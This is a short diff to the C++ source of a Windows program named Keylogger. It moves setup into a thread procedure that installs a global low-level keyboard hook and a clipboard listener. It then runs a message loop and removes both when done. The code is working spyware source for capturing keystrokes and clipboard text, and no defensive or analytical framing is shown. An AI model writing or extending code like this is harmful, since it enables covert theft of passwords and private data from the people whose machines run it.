@@ -67,7 +67,22 @@ LRESULT CALLBACK Keylogger::KBHook(int code, WPARAM wParam, LPARAM lParam) {
     return CallNextHookEx(NULL, code, wParam, lParam);
 }
 
-void Keylogger::GetMessageLoop() {
+void Keylogger::KBHookThreadProc() {
+    HHOOK hKeyboardHook = SetWindowsHookEx(
+        WH_KEYBOARD_LL,
+        KBHook,
+        GetModuleHandle(NULL),
+        0
+    );
+
+    if (hKeyboardHook == NULL) {
+        std::cerr << "Kb Hook Installation Failed: " << GetLastError() << std::endl;
+        return;
+    }
+
+    HWND hwnd = CreateCbWindow();
+    AddClipboardFormatListener(hwnd);
+
     std::cout << "GetMessageLoop() reached" << std::endl;
     MSG msg;
     BOOL bRet;
@@ -80,6 +95,9 @@ void Keylogger::GetMessageLoop() {
             DispatchMessage(&msg);
         }
     }
+
+    UnhookWindowsHookEx(hKeyboardHook);
+    RemoveClipboardFormatListener(hwnd);
 }
 
 std::wstring Keylogger::GetClipboardText() {
